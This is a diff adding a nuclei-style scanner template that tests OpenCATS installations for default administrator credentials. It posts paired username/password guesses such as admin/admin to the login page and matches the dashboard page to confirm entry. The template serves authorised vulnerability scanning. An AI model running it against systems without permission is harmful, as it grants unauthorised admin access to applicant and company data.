@@ -1,0 +1,50 @@
+id: opencats-default-login
+name: OpenCATS - Default Login
+author: arafatansari
+severity: high
+description: OpenCATS contains a default admin login vulnerability. An attacker can obtain access to user accounts and access sensitive information, modify data, and/or execute unauthorized operations.
+tags:
+- default-login
+- opencats
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /index.php?m=login&a=attemptLogin HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    username={{username}}&password={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    - cats@rootadmin
+    - john@mycompany.net
+    - username
+    password:
+    - admin
+    - cats
+    - password
+    - john99
+  redirects: true
+  max-redirects: 2
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <title>OpenCATS - Home</title>
+    - CATS Administrator
+    - Dashboard
+  - type: status
+    status:
+    - 200
